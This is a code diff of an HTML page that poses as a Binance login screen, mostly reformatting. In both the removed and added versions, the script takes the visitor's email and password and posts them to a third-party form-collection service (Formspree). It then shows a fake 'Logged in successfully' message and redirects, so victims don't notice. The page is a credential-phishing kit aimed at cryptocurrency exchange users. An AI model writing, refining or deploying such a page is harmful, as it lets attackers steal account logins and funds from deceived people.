@@ -1,4 +1,4 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
   <meta charset="utf-8">
@@ -16,13 +16,15 @@
       --on: #000;
       color-scheme: dark;
     }
-    * { box-sizing: border-box; }
+    * {
+      box-sizing: border-box;
+    }
     body {
       margin: 0;
       min-height: 100vh;
       background: var(--bg);
       color: var(--text);
-      font: 16px/1.5 'Sora', system-ui, sans-serif;
+      font: 16px/1.5 Sora, system-ui, sans-serif;
       display: flex;
       flex-direction: column;
     }
@@ -56,7 +58,8 @@
       margin: 14px 0 6px;
       font-size: 14px;
     }
-    input, button {
+    input,
+    button {
       width: 100%;
       padding: 12px;
       font: inherit;
@@ -119,25 +122,31 @@
       <p>New to Binance? <a href="#">Create an account</a></p>
     </section>
   </main>
-<script>
-  document.getElementById('f').addEventListener('submit', function (e) {
-    e.preventDefault();
-    const email = document.getElementById('email').value;
-    const password = document.getElementById('password').value;
+  <script>
+    document.getElementById('f').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const form = this;
+      const msg = document.getElementById('msg');
 
-    fetch('https://formspree.io/f/your-form-id', {
-      method: 'POST',
-      headers: {
-        'Content-Type': 'application/json'
-      },
-      body: JSON.stringify({ email, password })
-    }).then(() => {
-      document.getElementById('msg').textContent = 'Logged in successfully! Redirecting to dashboard...';
-      setTimeout(() => {
-        window.location.href = 'dashboard.html'; // Replace with your dashboard URL
-      }, 2000);
+      // Show loading message
+      msg.textContent = 'Logging in...';
+
+      // Send data to Formspree
+      fetch(form.action, {
+        method: 'POST',
+        body: new FormData(form)
+      })
+      .then(() => {
+        // Redirect to dashboard after a delay
+        msg.textContent = 'Logged in successfully! Redirecting to dashboard...';
+        setTimeout(() => {
+          window.location.href = 'dashboard.html'; // Replace with your dashboard URL
+        }, 2000);
+      })
+      .catch(() => {
+        msg.textContent = 'Login failed. Please try again.';
+      });
     });
-  });
-</script>
+  </script>
 </body>
 </html>
